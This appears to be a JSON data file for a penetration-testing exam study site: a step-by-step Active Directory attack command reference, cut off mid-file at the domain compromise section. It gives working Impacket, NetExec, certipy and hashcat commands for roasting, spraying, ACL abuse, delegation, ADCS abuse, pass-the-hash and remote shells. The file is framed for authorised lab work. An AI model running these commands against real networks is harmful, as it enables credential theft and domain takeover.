@@ -1,0 +1,1311 @@
+{
+ "id": "4011e51238b58122ac9bc9c86520d03e",
+ "slug": "active-directory",
+ "title": "Active Directory — Complete Command Reference",
+ "navTitle": "",
+ "icon": "🏰",
+ "sector": "ad",
+ "group": "ad",
+ "groupLabel": "Active Directory",
+ "kind": "ad",
+ "order": 10,
+ "reviewed": "2026-12-05",
+ "tags": [
+  "ad"
+ ],
+ "description": "the whole AD exam set on one page — from the provided credential to Domain Admin — in the order you actually use it.",
+ "intro": [],
+ "sections": [
+  {
+   "id": "active-directory-method-summary",
+   "title": "Method summary",
+   "rawTitle": "Method summary",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Objective",
+      "Technique",
+      "Section"
+     ],
+     "rows": [
+      [
+       "Map the domain",
+       "SMB/LDAP enumeration, SRV records",
+       "1-2"
+      ],
+      [
+       "Find weak credentials",
+       "AS-REP roast, Kerberoast, spraying",
+       "3"
+      ],
+      [
+       "Find the path",
+       "BloodHound",
+       "4"
+      ],
+      [
+       "Move sideways",
+       "ACL abuse, delegation, local admin",
+       "5-6"
+      ],
+      [
+       "Escalate to DA",
+       "ADCS, DCSync",
+       "7, 9"
+      ],
+      [
+       "Reach each machine",
+       "WinRM, SMB exec, RDP",
+       "8"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Priority:** Core / Conditional / Advanced. **Status:** **Lab Tested** = executed against an authorised lab target · **Simulated** = exercised with simulated output or fixtures · **Syntax Checked** = flags checked against the installed tool here · **Environment Dependent** = needs a specific tool, version or host configuration · **Documented** = standard technique, not run here."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-assumptions-and-scope",
+   "title": "Assumptions and scope",
+   "rawTitle": "Assumptions and scope",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The exam AD set provides a **username and password** — you start authenticated, not from a port scan.",
+      "All three machines in the set are in scope once you are working the set.",
+      "**Clock skew breaks Kerberos.** Sync before blaming a credential.",
+      "Metasploit modules are limited to **one** machine across the whole exam; assume AD work must be done with Impacket, NetExec and native tools."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-confirm-the-domain",
+   "title": "Confirm the domain",
+   "rawTitle": "1. Confirm the domain",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-01",
+     "n": "01",
+     "title": "Identify the DC and the domain",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nmap -sCV -p53,88,135,139,389,445,464,593,636,3268,3269,5985 <DOMAIN_CONTROLLER_IP>\nnxc smb <DOMAIN_CONTROLLER_IP>\ndig @<DOMAIN_CONTROLLER_IP> _ldap._tcp.<DOMAIN> SRV +short"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "hostname, domain (in the SMB banner and SRV answer), `signing: required` on a DC.",
+      "decision": "domain name confirmed → Step 02. Kerberos (88) closed → some attacks are unavailable; stick to NTLM/LDAP.",
+      "next": "Step 02.",
+      "mistake": "scanning the whole /24 before reading the credential sheet. In the AD set the DC is usually the first host you are pointed at.",
+      "evidence": "the banner and the SRV answer."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-02",
+     "n": "02",
+     "title": "Make names resolve",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "echo \"<DOMAIN_CONTROLLER_IP> <DOMAIN> <DC_HOSTNAME>.<DOMAIN> <DC_HOSTNAME>\" | sudo tee -a /etc/hosts\ngetent hosts <DOMAIN>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`getent` returning the DC address.",
+      "decision": "resolution works → Kerberos tools can use hostnames. Not resolving → every `getST`/`-k` command will fail with confusing errors.",
+      "next": "Step 03.",
+      "mistake": "adding only the short name. Kerberos service tickets use the FQDN.",
+      "evidence": "the `/etc/hosts` line."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-02a",
+     "n": "02a",
+     "title": "Unauthenticated AD sweep (no credentials)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "enum4linux-ng -A <DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "domain name, DC hostname, OS build, user and group lists, shares, and the password policy — all without a credential.",
+      "decision": "a user list appears → Step 08 (AS-REP) or Step 12 (username enumeration). Policy shown → respect the lockout threshold in Step 11. Access denied → the DC blocks null sessions; continue with a credential at Step 03.",
+      "next": "Step 08 or Step 12.",
+      "mistake": "treating the output as a complete user list. It is limited by null-session policy — cross-check with `kerbrute userenum` (Step 12).",
+      "evidence": "the domain, policy, and user list it returned."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-enumerate-with-the-provided-credential",
+   "title": "Enumerate with the provided credential",
+   "rawTitle": "2. Enumerate with the provided credential",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-03",
+     "n": "03",
+     "title": "One-pass domain sweep",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN> --users --groups --shares --loggedon-users --pass-pol"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`[+]` auth success, the user list, group membership, active sessions, and **lockout threshold**.",
+      "decision": "`(Pwn3d!)` → local admin, jump to Step 22. Valid but unprivileged → Step 04.",
+      "next": "Step 04.",
+      "mistake": "running `--users` before reading `--pass-pol`. Know the lockout count before you touch a password.",
+      "evidence": "the auth line (user@domain on host), user list, policy."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-04",
+     "n": "04",
+     "title": "Collect BloodHound data",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN> --bloodhound -c All --dns-server <DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a <code>.zip written to the current directory, one per collection.",
+      "decision": "collection succeeds → Step 13. LDAP denied → try `bloodhound-python` (Step 05).",
+      "next": "Step 13.",
+      "mistake": "leaving `--dns-server` off an internal domain — collection resolves nothing and produces a thin graph.",
+      "evidence": "the zip file and the time it was collected."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-05",
+     "n": "05",
+     "title": "BloodHound from Python (fallback)",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "bloodhound-python -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN> -ns <DOMAIN_CONTROLLER_IP> -c All"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Compressing output into...zip`.",
+      "decision": "zip produced → Step 13. Errors about DNS → check Step 02.",
+      "next": "Step 13.",
+      "mistake": "running it without `-ns`, which sends queries to your resolver instead of the DC.",
+      "evidence": "the zip."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-06",
+     "n": "06",
+     "title": "Raw LDAP query",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "ldapsearch -x -H ldap://<DOMAIN_CONTROLLER_IP> -D '<USERNAME>@<DOMAIN>' -w '<PASSWORD>' -b 'DC=<DOMAIN_PART1>,DC=<DOMAIN_PART2>' '(objectClass=user)' sAMAccountName description\n\n# same query through NetExec (compact output)\nnxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p <PASSWORD> --query \"(objectClass=user)\" \"sAMAccountName,description,memberOf\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "accounts with `description` fields holding passwords (a classic lab shortcut), and service-looking names.",
+      "decision": "a password in a description → validate it immediately (Step 11 constraints apply).",
+      "next": "Step 12 if the password works.",
+      "mistake": "forgetting to convert `corp.local` into `DC=corp,DC=local` in the base DN.",
+      "evidence": "the entry containing the credential."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-07",
+     "n": "07",
+     "title": "Read the password policy",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN> --pass-pol"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`Lockout threshold`, `Lockout duration`, `Minimum password length`, `Password history`.",
+      "decision": "threshold 0 = no lockout (spray freely but quietly). Threshold 3-5 → spray at most one password across all users, then stop.",
+      "next": "Step 11.",
+      "mistake": "interpreting a lockout duration of 30 minutes as \"safe to retry\". It is not — the counter resets on success only if configured that way.",
+      "evidence": "the policy table, quoted in the report if you spray."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-credential-attacks",
+   "title": "Credential attacks",
+   "rawTitle": "3. Credential attacks",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-08",
+     "n": "08",
+     "title": "AS-REP roasting",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# with a credential\nimpacket-GetNPUsers <DOMAIN>/<USERNAME>:'<PASSWORD>' -dc-ip <DOMAIN_CONTROLLER_IP> -request -outputfile <OUTPUT_FILE>\n# without any credential\nimpacket-GetNPUsers <DOMAIN>/ -dc-ip <DOMAIN_CONTROLLER_IP> -usersfile <USERLIST> -no-pass -format hashcat -outputfile <OUTPUT_FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`$krb5asrep$23$...` hashes written to the file.",
+      "decision": "hashes found → Step 10. Empty → no account has pre-authentication disabled; normal.",
+      "next": "Step 10.",
+      "mistake": "using `-request` with `-no-pass` and no user list — the tool has nobody to ask about.",
+      "evidence": "the hash file (redact the hash in the report, keep the account name)."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-09",
+     "n": "09",
+     "title": "Kerberoasting",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-GetUserSPNs <DOMAIN>/<USERNAME>:'<PASSWORD>' -dc-ip <DOMAIN_CONTROLLER_IP> -request -outputfile <OUTPUT_FILE>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "service accounts with SPNs and `$krb5tgs$23$...` hashes.",
+      "decision": "a service account with an SPN and a weak password is the classic path. Hash obtained → Step 10.",
+      "next": "Step 10.",
+      "mistake": "roasting an account that is already Domain Admin, cracking it, and then not checking whether its password works elsewhere.",
+      "evidence": "the SPN list and the hash file."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-10",
+     "n": "10",
+     "title": "Crack offline",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "hashcat -m 18200 <OUTPUT_FILE> <WORDLIST>      # AS-REP\nhashcat -m 13100 <OUTPUT_FILE> <WORDLIST>      # Kerberoast (RC4)\nhashcat -m 19700 <OUTPUT_FILE> <WORDLIST>      # Kerberoast (AES)\nhashcat -m 18200 <OUTPUT_FILE> --show"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`...:password` on the `--show` line.",
+      "decision": "cracked → validate on SMB/WinRM (Step 11 order). Not cracked → move to ACL pathfinding (Step 13); do not burn an hour on a wordlist.",
+      "next": "Step 11 or Step 13.",
+      "mistake": "using mode 13100 on an AES ticket — it will never crack. Check the hash prefix.",
+      "evidence": "the recovered password and which account it belongs to."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-11",
+     "n": "11",
+     "title": "Spray with the policy in mind",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <DOMAIN_CONTROLLER_IP> -u <USERLIST> -p '<PASSWORD>' -d <DOMAIN> --continue-on-success"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`[+]` lines with `(Pwn3d!)` or plain success.",
+      "decision": "stop at the lockout threshold minus one. One password across many users is a spray; many passwords against one user is an attack that locks the account.",
+      "next": "re-enumerate with any new identity (Step 03).",
+      "mistake": "spraying a password derived from the season/year without checking complexity policy first.",
+      "evidence": "which users succeeded, and the policy that made it safe."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-12",
+     "n": "12",
+     "title": "Username enumeration without credentials",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "kerbrute userenum -d <DOMAIN> --dc <DOMAIN_CONTROLLER_IP> <USERLIST>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`VALID USERNAME` lines.",
+      "decision": "valid names → Step 08 (`-no-pass`) and Step 11.",
+      "next": "Step 08.",
+      "mistake": "a huge wordlist against Kerberos triggers alerts and takes hours; use a targeted list built from the domain naming convention.",
+      "evidence": "the valid-name list."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-read-bloodhound",
+   "title": "Read BloodHound",
+   "rawTitle": "4. Read BloodHound",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-13",
+     "n": "13",
+     "title": "Load and query",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a path of 2-4 edges ending at a group or a machine you can reach. The shortest path is usually the intended one.",
+      "decision": "edge is an ACL → Step 14. Delegation → Step 16-18. ADCS → Step 19.",
+      "next": "the section the edge points to.",
+      "mistake": "staring at the graph instead of the query list. The prebuilt queries answer most exam questions in one click.",
+      "evidence": "a screenshot of the path, with the edge labels visible."
+     },
+     "nextStep": "",
+     "notes": "1. `sudo neo4j start`, then open BloodHound and log in.\n2. Upload the zip from Step 04/05 (drag into the UI).\n3. Mark your owned users/computers as **Owned**.\n4. Run the built-in queries, in this order:\n- **Shortest Paths to Domain Admins from Owned Principals**\n- **Find Principals with DCSync Rights**\n- **List all Kerberoastable Accounts**\n- **Find AS-REP Roastable Users**\n- **Find Computers with Unconstrained Delegation**\n- **Shortest Paths to Unconstrained Delegation Systems**",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-acl-abuse",
+   "title": "ACL abuse",
+   "rawTitle": "5. ACL abuse",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-14",
+     "n": "14",
+     "title": "Match the edge to the tool",
+     "priority": "Core",
+     "priorityRaw": "",
+     "runOn": "unspecified",
+     "status": "Documented",
+     "statusRaw": "",
+     "commands": [],
+     "outputs": [],
+     "fields": {
+      "lookFor": "",
+      "decision": "",
+      "next": "",
+      "mistake": "",
+      "evidence": ""
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [
+      {
+       "type": "table",
+       "headers": [
+        "BloodHound edge",
+        "What it lets you do",
+        "Tool"
+       ],
+       "rows": [
+        [
+         "`ForceChangePassword`",
+         "Set the target's password without knowing it",
+         "`net rpc password`"
+        ],
+        [
+         "`GenericAll` on a user",
+         "Reset password, or targeted Kerberoast",
+         "`net rpc password` / `bloodyAD`"
+        ],
+        [
+         "`GenericWrite` on a user",
+         "Write `servicePrincipalName` → targeted Kerberoast",
+         "`bloodyAD`"
+        ],
+        [
+         "`AddMember`",
+         "Add yourself to a privileged group",
+         "`net rpc group addmem`"
+        ],
+        [
+         "`WriteDACL`",
+         "Grant yourself FullControl, then abuse it",
+         "`impacket-dacledit`"
+        ],
+        [
+         "`WriteOwner`",
+         "Take ownership, then change the DACL",
+         "`impacket-owneredit`"
+        ],
+        [
+         "`GenericAll` on a computer",
+         "RBCD",
+         "Step 18"
+        ]
+       ]
+      }
+     ],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-15",
+     "n": "15",
+     "title": "Execute the ACL abuse",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "# ForceChangePassword / GenericAll on a user\nnet rpc password '<TARGET_USER>' '<NEW_PASSWORD>' -U '<DOMAIN>/<USERNAME>%<PASSWORD>' -S <DOMAIN_CONTROLLER_IP>\n\n# AddMember\nnet rpc group addmem '<TARGET_GROUP>' '<USERNAME>' -U '<DOMAIN>/<USERNAME>%<PASSWORD>' -S <DOMAIN_CONTROLLER_IP>\n\n# WriteDACL -> give yourself FullControl\nimpacket-dacledit -action write -rights FullControl -principal <USERNAME> -target <TARGET_ACCOUNT> -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'\n\n# WriteOwner\nimpacket-owneredit -action write -new-owner <USERNAME> -target <TARGET_ACCOUNT> -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`password changed`, `DACL modified`, or a group membership confirmation.",
+      "decision": "password reset → authenticate as the target and re-run Step 03. DACL written → repeat the abuse you just granted yourself.",
+      "next": "Step 03 with the new identity.",
+      "mistake": "changing a password on an account that is already in use by a service — you break the box and lose points. Prefer targeted Kerberoast where possible.",
+      "evidence": "the command and its confirmation, plus the new access it produced. > `bloodyAD` is the cleanest tool for targeted Kerberoast (`set object <TARGET> servicePrincipalName -v 'http/fake'`), but it is **not installed here**. Install with `pipx install bloodyAD` before relying on it."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-delegation",
+   "title": "Delegation",
+   "rawTitle": "6. Delegation",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-16",
+     "n": "16",
+     "title": "Unconstrained delegation",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Documented",
+     "statusRaw": "Documented",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN> --query \"(userAccountControl:1.2.840.113556.1.4.803:=524288)\" \"sAMAccountName\""
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "computer accounts trusted for delegation (often the DC itself — that is expected).",
+      "decision": "a **non-DC** host with unconstrained delegation → coerce an admin to authenticate to it (PrinterBug / PetitPotam / Coercer), capture the ticket, then pass-the-ticket.",
+      "next": "coercion tooling of your choice; validate it exists on your Kali build first.",
+      "mistake": "coercing the DC into itself — the resulting ticket is useless for escalation.",
+      "evidence": "the delegation flag, the coercion command, and the captured ticket."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-17",
+     "n": "17",
+     "title": "Constrained delegation",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-getST -spn <SERVICE>/<TARGET_HOST> -impersonate Administrator -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'\nexport KRB5CCNAME=<USERNAME>.ccache"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "a `.ccache` written for the impersonated user.",
+      "decision": "ticket obtained → use `-k -no-pass` with Impacket against the allowed SPN only.",
+      "next": "use the ticket (Step 21).",
+      "mistake": "requesting an SPN the account is not allowed to delegate to — the KDC refuses, and the error does not say why.",
+      "evidence": "`msDS-AllowedToDelegateTo` and the ticket request."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos",
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-18",
+     "n": "18",
+     "title": "Resource-based constrained delegation (RBCD)",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "impacket-addcomputer -computer-name 'FAKE$' -computer-pass '<NEW_PASSWORD>' -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'\nimpacket-rbcd -delegate-from 'FAKE$' -delegate-to '<TARGET_COMPUTER$>' -action write -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/<USERNAME>:<PASSWORD>'\nimpacket-getST -spn cifs/<TARGET_HOST> -impersonate Administrator -dc-ip <DOMAIN_CONTROLLER_IP> '<DOMAIN>/FAKE$:<NEW_PASSWORD>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "the RBCD write succeeding, then a service ticket for Administrator.",
+      "decision": "`addcomputer` denied (`MachineAccountQuota = 0`) → RBCD needs an existing computer account you control.",
+      "next": "Step 21 with the ticket.",
+      "mistake": "forgetting the trailing `$` on computer names — they are machine accounts, not users.",
+      "evidence": "the RBCD attribute before/after, and the ticket."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "kerberos",
+     "tags": [
+      "kerberos",
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-adcs",
+   "title": "ADCS",
+   "rawTitle": "7. ADCS",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-19",
+     "n": "19",
+     "title": "Find vulnerable templates",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Environment Dependent",
+     "statusRaw": "Environment Dependent",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "certipy find -u '<USERNAME>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DOMAIN_CONTROLLER_IP> -vulnerable -stdout"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "`certipy` comes from the PyPI package `certipy-ad` (`pipx install certipy-ad`) — the executable is still `certipy`. It is **not** installed on the build host used for this audit, and its flags changed between v4 and v5: run `certipy -h` on your install before trusting the line above.",
+      "lookFor": "ESC1 (enrollee supplies subject), ESC8 (HTTP enrollment + relay), ESC4 (writable template).",
+      "decision": "a vulnerable template you can enrol in → Step 20. ESC8 → relay to the CA (Advanced, needs coercion).",
+      "next": "Step 20.",
+      "mistake": "`certipy` is **not installed** on this machine — `pipx install certipy-ad` first, and expect version-dependent flags.",
+      "evidence": "the vulnerable template name and the ESC number."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-20",
+     "n": "20",
+     "title": "Request a certificate as Administrator",
+     "priority": "Advanced",
+     "priorityRaw": "Advanced",
+     "runOn": "kali",
+     "status": "Environment Dependent",
+     "statusRaw": "Environment Dependent",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "certipy req -u '<USERNAME>@<DOMAIN>' -p '<PASSWORD>' -ca '<CA_NAME>' -template '<TEMPLATE>' -upn 'administrator@<DOMAIN>' -dc-ip <DOMAIN_CONTROLLER_IP>\ncertipy auth -pfx administrator.pfx -dc-ip <DOMAIN_CONTROLLER_IP>"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "prereqs": "the same `certipy-ad` install as Step 19 (**not** installed on the build host used for this audit), plus the CA name and template from Step 19. In certipy v5 the `req`/`auth` flow moved its output files, so read `certipy -h` and the <code>.pfx path it reports rather than assuming `administrator.pfx`.",
+      "lookFor": "a <code>.pfx and then an NT hash from `auth`.",
+      "decision": "hash returned → pass-the-hash (Step 22) or DCSync (Step 23).",
+      "next": "Step 23.",
+      "mistake": "requesting the certificate before checking that the template allows the UPN you need.",
+      "evidence": "the issued certificate, and the NT hash it produced."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-lateral-movement",
+   "title": "Lateral movement",
+   "rawTitle": "8. Lateral movement",
+   "blocks": [
+    {
+     "type": "step",
+     "id": "active-directory-21",
+     "n": "21",
+     "title": "Reach the next machine",
+     "priority": "Core",
+     "priorityRaw": "Core",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc winrm <TARGET_IP> -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -p '<PASSWORD>'\nimpacket-wmiexec '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'\nimpacket-psexec '<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`(Pwn3d!)` on WinRM, or a shell prompt from Impacket.",
+      "decision": "WinRM open and admin → `evil-winrm` is the most stable shell. SMB only → `wmiexec` (quieter than `psexec`).",
+      "next": "local enumeration on the host, then Step 23 if you are admin on the DC.",
+      "mistake": "`psexec` drops a service binary and is noisy; it can also fail on hardened hosts. Try `wmiexec` first.",
+      "evidence": "the shell prompt plus `whoami /priv`."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    },
+    {
+     "type": "step",
+     "id": "active-directory-22",
+     "n": "22",
+     "title": "Pass-the-hash",
+     "priority": "Conditional",
+     "priorityRaw": "Conditional",
+     "runOn": "kali",
+     "status": "Syntax Checked",
+     "statusRaw": "Syntax Checked",
+     "commands": [
+      {
+       "lang": "bash",
+       "code": "nxc smb <TARGET_IP> -u <USERNAME> -H '<NTHASH>' -d <DOMAIN>\nevil-winrm -i <TARGET_IP> -u <USERNAME> -H '<NTHASH>'"
+      }
+     ],
+     "outputs": [],
+     "fields": {
+      "lookFor": "`[+]` auth success without a plaintext password.",
+      "decision": "hash works → same access as the password would give.",
+      "next": "Step 21.",
+      "mistake": "passing an LM hash, or the NT hash of a machine account you have not yet found a use for.",
+      "evidence": "the auth success line and where the hash came from."
+     },
+     "nextStep": "",
+     "notes": "",
+     "tables": [],
+     "service": "ad",
+     "tags": [
+      "ad"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "active-directory-domain-compromise",
+   "title": "Domain compromise",
+   "rawTitle": "9. Domain compromise",
+   "blocks": [
